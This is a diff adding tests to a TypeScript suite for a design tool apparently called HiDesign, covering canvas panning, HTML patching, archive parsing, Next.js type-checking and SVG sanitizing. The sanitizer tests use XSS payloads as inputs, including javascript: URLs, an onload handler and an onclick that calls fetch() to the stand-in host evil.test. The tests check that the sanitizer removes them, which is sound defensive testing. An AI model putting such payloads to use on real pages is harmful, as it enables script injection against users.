@@ -1,5 +1,5 @@
 import assert from 'node:assert/strict';
-import { spawn } from 'node:child_process';
+import { execFileSync, spawn } from 'node:child_process';
 import fs from 'node:fs';
 import fsp from 'node:fs/promises';
 import net from 'node:net';
@@ -30,7 +30,10 @@ import {
 } from '../packages/db/src/index';
 import { findHeadlessBrowserBinary } from '../packages/agent-core/src/websiteBrowserCapture';
 import { buildManualEditBridge } from '../packages/open-design-kit/src/edit-mode/bridge';
-import { computeMinimalTextChange } from '../packages/open-design-kit/src/edit-mode/codeLocator';
+import {
+  computeMinimalTextChange,
+  indexHtmlSourceOdElements,
+} from '../packages/open-design-kit/src/edit-mode/codeLocator';
 import { buildFigmaPasteableSvgFromTarget } from '../packages/open-design-kit/src/edit-mode/figmaSvg';
 import { stampSourceIds } from '../packages/open-design-kit/src/edit-mode/inject';
 import { applyManualEditPatch } from '../packages/open-design-kit/src/edit-mode/source-patches';
@@ -1263,6 +1266,20 @@ test(
       assert.equal(flowStats.brokenEdges, 1);
       assert.equal(flowStats.validEdges, 2);
 
+      // Verify Spacebar activates pan cursor on Flow Canvas and window blur releases stuck pan state in real DOM
+      await evalInPage(
+        `window.dispatchEvent(new KeyboardEvent('keydown', { key: ' ', code: 'Space', bubbles: true }))`
+      );
+      await waitForCondition(
+        'Flow Canvas enters cursor-grab on Spacebar keydown',
+        `(document.querySelector('[data-hidesign-flow-canvas="true"]')?.className || '').includes('cursor-grab')`
+      );
+      await evalInPage(`window.dispatchEvent(new Event('blur'))`);
+      await waitForCondition(
+        'Flow Canvas releases Spacebar pan state on window blur',
+        `(document.querySelector('[data-hidesign-flow-canvas="true"]')?.className || '').includes('cursor-default')`
+      );
+
       // Exit Flow Canvas back to normal preview
       await evalInPage(`document.querySelector('[data-hidesign-flow-canvas-toggle="true"]').click()`);
       await waitForCondition(
@@ -2067,6 +2084,14 @@ test('Review Hardening C & D: /api/mcp concurrent atomic writes & trash rejectio
       hasAttribute(k: string) {
         return this.attrs.has(k);
       }
+      replaceWith(next: MiniEl) {
+        if (!this.parentNode) return;
+        const idx = this.parentNode.children.indexOf(this);
+        if (idx >= 0) {
+          next.parentNode = this.parentNode;
+          this.parentNode.children[idx] = next;
+        }
+      }
       querySelectorAll(sel: string): MiniEl[] {
         const out: MiniEl[] = [];
         const am = /^\[([a-zA-Z0-9_-]+)="([^"]*)"\]$/.exec(sel);
@@ -2168,6 +2193,29 @@ test('Review Hardening C & D: /api/mcp concurrent atomic writes & trash rejectio
       domIdMatches.length,
       `Duplicate subtree left colliding HTML id: ${domIdMatches.join(', ')}`
     );
+
+    // set-outer-html preserves non-colliding own child data-od-id while deduplicating cloned children
+    const repRes = applyManualEditPatch(cardHtml, {
+      id: 'c-root',
+      kind: 'set-outer-html',
+      html: '<div id="card-root" data-od-id="c-root"><span data-od-id="c-fo-span">Kept</span><span data-od-id="c-fo-span">Cloned</span></div>',
+    });
+    assert.equal(repRes.ok, true);
+    assert.match(repRes.source, /<span data-od-id="c-fo-span">Kept<\/span>/);
+    assert.match(repRes.source, /<span data-od-id="od-el-\d+">Cloned<\/span>/);
+    const repOdIds = Array.from(repRes.source.matchAll(/data-od-id="([^"]+)"/g)).map((m) => m[1]);
+    assert.equal(new Set(repOdIds).size, repOdIds.length);
+
+    // insert-html deduplicates colliding DOM id attributes across repeated snippet insertions
+    const insRes = applyManualEditPatch(cardHtml, {
+      id: 'c-root',
+      kind: 'insert-html',
+      position: 'after',
+      html: '<div id="field-1">Inserted</div>',
+    });
+    assert.equal(insRes.ok, true);
+    const insDomIds = Array.from(insRes.source.matchAll(/\sid="([^"]+)"/g)).map((m) => m[1]);
+    assert.equal(new Set(insDomIds).size, insDomIds.length);
   } finally {
     if (!prevDomParser) delete (globalThis as any).DOMParser;
   }
@@ -2210,5 +2258,198 @@ test('Review Hardening C & D: /api/mcp concurrent atomic writes & trash rejectio
     makeTarget('img', '<img src="javascript:alert(1)">', 'javascript:alert(1)')
   );
   assert.doesNotMatch(jsImgSvg, /javascript:/i);
+});
+
+test('Review Hardening E: built-in/CJK archive DS preservation, Spec HTML genui decisions, Next.js tsc --noEmit on Link/style/feFuncR collisions, quote/comment-safe MCP patcher, surrogate/locator parity & zero-ws SVG sanitizer', async () => {
+  // 1. parseHiDesignProjectArchive covers all 35 built-in catalog slugs + non-ASCII CJK custom DS slugs
+  const figmaParsed = parseHiDesignProjectArchive({
+    format: 'hidesign-project-archive/v1',
+    project: { name: 'Figma Shadow', productGraph: { designSystemSlug: 'figma' } },
+    customDesignSystem: {
+      slug: 'figma',
+      manifest: { name: 'Shadow Figma' },
+      tokensCss: ':root { --accent: #111; }',
+    },
+  });
+  assert.equal(figmaParsed.customDesignSystem?.slug, 'custom-figma');
+  assert.equal(figmaParsed.project.productGraph.designSystemSlug, 'custom-figma');
+
+  const cjkParsed = parseHiDesignProjectArchive({
+    format: 'hidesign-project-archive/v1',
+    project: { name: 'CJK Brand', productGraph: { designSystemSlug: '星云品牌' } },
+    customDesignSystem: {
+      slug: '星云品牌',
+      manifest: { name: '星云品牌' },
+      tokensCss: ':root { --accent: #e11d48; }',
+    },
+  });
+  assert.equal(cjkParsed.customDesignSystem?.slug, 'custom-imported');
+  assert.equal(cjkParsed.project.productGraph.designSystemSlug, 'custom-imported');
+
+  // 2. Merged Product Spec HTML renders resolved genuiSurfaces scope decisions in #sec-brief
+  const nowIso = new Date().toISOString();
+  const specProj: ProjectRecord = {
+    id: 'p-spec-genui',
+    workspaceId: 'ws-demo',
+    name: 'Scope Spec App',
+    slug: 'scope-spec',
+    activeStage: 'prototype',
+    activeScreenFilePath: 'index.html',
+    shareSlug: '',
+    shareEnabled: false,
+    sketchSceneJson: '{}',
+    files: {
+      'index.html': `<!doctype html><html><body>
+        <section data-component="Link"><div>Nav</div></section>
+        <div style="/* note; bad: key */ position: relative !important; background-image: url(&quot;data:image/svg+xml;utf8,<svg/>&quot;)">
+          <a href="admin//users/.html">Users</a>
+          <time datetime="2026-12-27">Today</time>
+          <svg viewbox="0 0 24 24"><filter id="f1"><fecomponenttransfer><fefuncr type="linear"/><fefunca type="identity"/></fecomponenttransfer></filter></svg>
+        </div>
+      </body></html>`,
+      'admin//users/.html': '<!doctype html><html><body><main>Users</main></body></html>',
+    },
+    productGraph: {
+      brief: 'Enterprise portal',
+      activeTensionId: '',
+      designSystemSlug: 'claude',
+      wireframeTemplateSlug: 'wireframe-sketch',
+      prototypeTemplateSlug: 'web-prototype',
+      tweaks: { densityScale: 1, fontMood: 'design-system', darkMode: false },
+      tensionCards: [],
+      genuiSurfaces: [
+        {
+          id: 'surf-sso',
+          kind: 'multi-choice',
+          title: 'Security Scope',
+          options: [{ id: 'saml', label: 'SAML Enterprise SSO' }],
+          resolvedValue: ['saml'],
+        },
+      ],
+      screens: [
+        { id: 's1', code: '01', title: 'Home', route: '/', filePath: 'index.html', purpose: '' },
+        { id: 's2', code: '02', title: 'Users', route: '/admin/users', filePath: 'admin//users/.html', purpose: '' },
+      ],
+    },
+    versions: [],
+    comments: [],
+    critiques: [],
+    messages: [],
+    updatedAt: nowIso,
+  };
+
+  const mergedDoc = buildMergedProductSpecDocument(specProj, { tokensCss: ':root {}', locale: 'en' });
+  assert.match(mergedDoc.html, /Confirmed Scope &amp; Functional Decisions/);
+  assert.match(mergedDoc.html, /SAML Enterprise SSO/);
+
+  // 3. Real strict `tsc --noEmit` compilation on generated Next.js bundle with Link collision, CSS comment/!important/&quot; data-URI, datetime, feComponentTransfer/feFuncR & clean slash route
+  assert.equal(screenFilePathToRoute('admin//users/.html', 'index.html'), '/admin/users');
+  const tmpTsc = await fsp.mkdtemp(path.join(os.tmpdir(), 'hd-p1b-tsc-e-'));
+  try {
+    const entries = buildInteractiveNextJsBundle({ project: specProj, tokensCss: ':root {}' });
+    assert.ok(entries.some((e) => e.name === 'nextjs/app/admin/users/page.tsx'));
+    for (const e of entries) {
+      const dest = path.join(tmpTsc, e.name);
+      await fsp.mkdir(path.dirname(dest), { recursive: true });
+      await fsp.writeFile(dest, e.content, 'utf8');
+    }
+    await fsp.symlink(path.join(process.cwd(), 'node_modules'), path.join(tmpTsc, 'nextjs/node_modules'));
+    execFileSync(
+      path.join(process.cwd(), 'node_modules/.bin/tsc'),
+      ['--noEmit', '-p', path.join(tmpTsc, 'nextjs/tsconfig.json')],
+      { stdio: 'pipe' }
+    );
+  } finally {
+    await fsp.rm(tmpTsc, { recursive: true, force: true }).catch(() => undefined);
+  }
+
+  // 4. /api/mcp quote-aware (`->` in attr), HTML-comment-aware, and data-URI semicolon-safe element patching
+  const prevDataDir = process.env.HIDESIGN_DATA_DIR;
+  const prevAuthMode = process.env.HIDESIGN_AUTH_MODE;
+  const tmpMcp = await fsp.mkdtemp(path.join(os.tmpdir(), 'hd-p1b-mcp-quote-'));
+  process.env.HIDESIGN_DATA_DIR = tmpMcp;
+  process.env.HIDESIGN_AUTH_MODE = 'none';
+  try {
+    const base = await createNewProject('MCP Quote Safe', 'test');
+    const saved = await saveProject({
+      ...base,
+      files: {
+        'index.html': `<!doctype html><html><body>
+          <button title="Next -> Step 2" data-od-id="btn-gt">Continue</button>
+          <div data-od-id="box-uri" style="background-image: url(data:image/svg+xml;utf8,<svg/>); color: red"><!-- <div>draft --><span>Body</span></div>
+        </body></html>`,
+      },
+    });
+    const { token: pat } = await createPersonalAccessToken({
+      userId: 'self-hosted-owner',
+      workspaceId: 'ws-demo',
+      name: 'Quote PAT',
+      scopes: ['read', 'write'],
+    });
+    const callPatch = async (args: Record<string, unknown>) => {
+      const res = await mcpPost(
+        new Request('http://localhost:3000/api/mcp', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json', Authorization: `Bearer ${pat}` },
+          body: JSON.stringify({
+            jsonrpc: '2.0',
+            id: 1,
+            method: 'tools/call',
+            params: { name: 'patch_screen_element', arguments: { projectId: saved.id, ...args } },
+          }),
+        })
+      );
+      return (await res.json()) as any;
+    };
+    const r1 = await callPatch({ odId: 'btn-gt', text: 'Proceed' });
+    assert.equal(r1.result.isError, undefined);
+    const r2 = await callPatch({ odId: 'box-uri', styles: { fontWeight: '600' } });
+    assert.equal(r2.result.isError, undefined);
+    const after = await getProjectById(saved.id, 'ws-demo');
+    assert.match(after?.files['index.html'] || '', />Proceed<\/button>/);
+    assert.match(
+      after?.files['index.html'] || '',
+      /background-image: url\(data:image\/svg\+xml;utf8,<svg\/>\); color: red; font-weight: 600/
+    );
+  } finally {
+    await flushPendingProjectStoreWrites(tmpMcp).catch(() => undefined);
+    process.env.HIDESIGN_DATA_DIR = prevDataDir;
+    if (prevAuthMode === undefined) delete process.env.HIDESIGN_AUTH_MODE;
+    else process.env.HIDESIGN_AUTH_MODE = prevAuthMode;
+    await fsp.rm(tmpMcp, { recursive: true, force: true }).catch(() => undefined);
+  }
+
+  // 5. Surrogate boundary at prefix === minLen & stampSourceIds <-> indexHtmlSourceOdElements parity
+  assert.deepEqual(computeMinimalTextChange('abc\uD83D', 'abc\uD83D\uDE80'), {
+    from: 3,
+    to: 4,
+    insert: '\uD83D\uDE80',
+  });
+  const emptyAttrHtml = '<svg><path data-od-id=""/></svg><div>Synced</div>';
+  const stampedParity = stampSourceIds(emptyAttrHtml);
+  const indexedParity = indexHtmlSourceOdElements(emptyAttrHtml);
+  assert.match(stampedParity, /<div data-od-id="od-el-3">Synced<\/div>/);
+  assert.deepEqual(
+    indexedParity.map((s) => `${s.tagName}:${s.odId}`),
+    ['svg:od-el-1', 'path:od-el-2', 'div:od-el-3']
+  );
+
+  // 6. figmaSvg zero-whitespace onload, entity-encoded javascript:, and unquoted URL with '/'
+  const hardenedSvg = buildFigmaPasteableSvgFromTarget({
+    id: 'od-svg-e',
+    tagName: 'svg',
+    label: 'svg',
+    kind: 'container',
+    text: '',
+    rect: { x: 0, y: 0, width: 24, height: 24 },
+    styles: {} as any,
+    fields: {},
+    attributes: {},
+    isLayoutContainer: false,
+    outerHtml:
+      '<svg viewBox="0 0 24 24"onload="alert(1)"><a href="&#x6a;avascript:evil()"><rect onclick=fetch("https://evil.test/p") /></a></svg>',
+  });
+  assert.doesNotMatch(hardenedSvg, /onload|onclick|javascript|evil\.test/i);
+  assert.match(hardenedSvg, /<rect \/>/);
 });
 
